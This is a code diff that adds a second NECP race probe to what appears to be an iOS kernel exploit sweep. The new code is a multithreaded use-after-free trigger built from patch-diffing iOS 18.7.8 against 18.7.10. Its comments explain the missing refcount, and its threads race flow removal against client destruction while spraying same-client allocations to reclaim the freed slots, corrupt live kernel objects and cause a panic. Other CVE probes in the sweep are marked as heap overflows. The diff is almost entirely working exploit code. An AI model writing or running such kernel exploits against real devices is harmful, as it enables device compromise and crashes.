@@ -2021,6 +2021,142 @@ static void necp_uaf_probe(void)
     close(fd);
 }
 
+// ===== NECP race v2: REMOVE_FLOW x N vs REMOVE(client) + same-client ADD_FLOW reclaim =====
+// Static diff 18.7.8->18.7.10 (kc_1878_xs vs kc_18710, paired by mnemonic
+// similarity): necp_client_remove_flow @0x80ee850->0x80ef128 gained an atomic
+// refcount protocol (ldaddl/ldapr on reg+0x58) plus a
+// "necp_flow_registration_count underflow" check, and necp_client_remove
+// @0x80eb190->0x80eba10 gained matching ldaddl/ldadd release logic. On 18.7.8
+// the registration has NO refcount: REMOVE_FLOW unlinks it from fd+global RB
+// trees under NECP_FD_LOCK then frees it under NECP_CLIENT_LOCK, while
+// REMOVE(client) -> necp_destroy_client() frees every registration still in
+// client->flow_registrations. A REMOVE_FLOW that unlinks but gets preempted
+// before CLIENT_LOCK leaves its reg for destroy_client to free; the REMOVE_FLOW
+// thread then dereferences the freed object (reg->client check) and, if the
+// kalloc slot was reclaimed by a same-client registration (reg->client ==
+// client), destroys a LIVE registration still linked in fd->flows/global trees
+// -> dangling RB node -> UAF/double-free/panic.
+typedef struct {
+    int fd;
+    uint8_t id[16];      // client_id for REMOVE, or flow registration_id
+    volatile int *go;
+    volatile int *stop;
+    int action;
+    int rc;
+} necp_r2_t;
+
+static void *necp_r2_once(void *arg)
+{
+    necp_r2_t *r = (necp_r2_t *)arg;
+    while (!*r->go) { }
+    r->rc = (int)syscall(SYS_NECP_CLIENT_ACT, r->fd, r->action,
+                         r->id, 16, NULL, 0);
+    return NULL;
+}
+
+static void *necp_r2_addflow_spam(void *arg)
+{
+    necp_r2_t *r = (necp_r2_t *)arg;
+    struct necp_add_flow_req req;
+    while (!*r->go) { }
+    while (!*r->stop) {
+        memset(&req, 0, sizeof(req));
+        syscall(SYS_NECP_CLIENT_ACT, r->fd, NECP_ACT_ADD_FLOW,
+                r->id, 16, &req, sizeof(req));
+    }
+    return NULL;
+}
+
+static void necp_race2_probe(void)
+{
+    printf("[i] necp2: REMOVE_FLOW vs REMOVE(client) + reclaim spam start\n");
+    uint8_t params[9] = { NECP_PARAM_FLAGS, 4,0,0,0, 0,0,0,0 };
+
+    const int NFLOWS = 8;
+    const int NSPAM  = 3;
+    const int ITERS  = 4000;
+    int it_done = 0, add_ok = 0, flow_ok = 0;
+    int rm_ok = 0, rf_ok = 0, spam_n = 0;
+    volatile int go = 0, stop = 0;
+
+    for (int it = 0; it < ITERS; it++) {
+        int fd = (int)syscall(SYS_NECP_OPEN, 0);
+        if (fd < 0) break;
+
+        uint8_t cid[16]; memset(cid, 0, sizeof(cid));
+        int rc = (int)syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_ADD,
+                              cid, sizeof(cid), params, sizeof(params));
+        if (rc != 0) { close(fd); if (it > 50) break; continue; }
+        add_ok++;
+
+        uint8_t fids[NFLOWS][16]; int nf = 0;
+        for (int k = 0; k < NFLOWS; k++) {
+            struct necp_add_flow_req r; memset(&r, 0, sizeof(r));
+            rc = (int)syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_ADD_FLOW,
+                              cid, sizeof(cid), &r, sizeof(r));
+            if (rc != 0) break;
+            memcpy(fids[nf++], r.registration_id, 16);
+        }
+        flow_ok += nf;
+        if (nf == 0) { close(fd); continue; }
+
+        enum { MAXTH = 1 + 8 + 3 };
+        necp_r2_t args[MAXTH];
+        pthread_t th[MAXTH];
+        int nth = 0;
+
+        // REMOVE(client) - destroy_client frees all client->flow_registrations
+        args[nth] = (necp_r2_t){ fd, {0}, &go, &stop, NECP_ACT_REMOVE, 0 };
+        memcpy(args[nth].id, cid, 16);
+        pthread_create(&th[nth], NULL, necp_r2_once, &args[nth]); nth++;
+
+        // REMOVE_FLOW on each registered flow
+        for (int k = 0; k < nf; k++) {
+            args[nth] = (necp_r2_t){ fd, {0}, &go, &stop, NECP_ACT_REMOVE_FLOW, 0 };
+            memcpy(args[nth].id, fids[k], 16);
+            pthread_create(&th[nth], NULL, necp_r2_once, &args[nth]); nth++;
+        }
+
+        // same-client ADD_FLOW spam: reclaims freed reg slots with objects
+        // whose ->client == our client, so the stale REMOVE_FLOW passes the
+        // reg->client==client check and destroys a LIVE registration
+        for (int k = 0; k < NSPAM; k++) {
+            args[nth] = (necp_r2_t){ fd, {0}, &go, &stop, NECP_ACT_ADD_FLOW, 0 };
+            memcpy(args[nth].id, cid, 16);
+            pthread_create(&th[nth], NULL, necp_r2_addflow_spam, &args[nth]); nth++;
+        }
+
+        go = 1;
+        // join one-shot racers: args[0]=REMOVE, args[1..nf]=REMOVE_FLOW.
+        // spam threads (nf+1..) stay blocked on stop until after this.
+        pthread_join(th[0], NULL);
+        for (int k = 1; k <= nf; k++) pthread_join(th[k], NULL);
+        if (args[0].rc == 0) rm_ok++;
+        for (int k = 1; k <= nf; k++) if (args[k].rc == 0) rf_ok++;
+        // let spam run a moment then stop
+        for (volatile int s = 0; s < 2000; s++) { }
+        stop = 1;
+        for (int k = nf + 1; k < nth; k++) pthread_join(th[k], NULL);
+        spam_n += NSPAM;
+        go = 0; stop = 0;
+
+        // cleanup whatever survived (may itself hit dangling regs -> panic)
+        uint8_t c2[16]; memset(c2, 0, sizeof(c2));
+        syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_ADD, c2, 16, params, sizeof(params));
+        close(fd);
+        it_done++;
+
+        if ((it % 250) == 249)
+            printf("[i] necp2: it=%d adds=%d flows=%d rm=%d rf=%d\n",
+                   it + 1, add_ok, flow_ok, rm_ok, rf_ok);
+    }
+
+    printf("[i] necp2: done iters=%d adds=%d flows=%d rm=%d rf=%d spam=%d - PANIC=hit\n",
+           it_done, add_ok, flow_ok, rm_ok, rf_ok, spam_n);
+    sum_line("necp2: REMOVE_FLOW/REMOVE race done iters=%d adds=%d flows=%d rm=%d rf=%d spam=%d - PANIC=hit",
+             it_done, add_ok, flow_ok, rm_ok, rf_ok, spam_n);
+}
+
 // ===== CVE-2026-64747 AppleAVE2UserClient direct IOKit probe =====
 // Wire format RE'd from macOS kext 905.40.1 (github.com/eddinos2/CVE-2026-64747).
 // iOS 18.7.8 kext = 803.73.1 (from kernelcache Info.plist). Selector table may
@@ -2664,7 +2800,8 @@ static void ane_prewire_probe(void)
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(ane_prewire_probe); // 43748 H11ANEIn prewire OOB heap write - may panic
-        SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race - LAST, may panic
+        SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race
+        SWEEP_PHASE(necp_race2_probe);  // 43778 v2: REMOVE_FLOW x8 vs REMOVE + same-client reclaim - LAST, may panic
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
         printf("[i] AVETest: slim sweep finished\n");
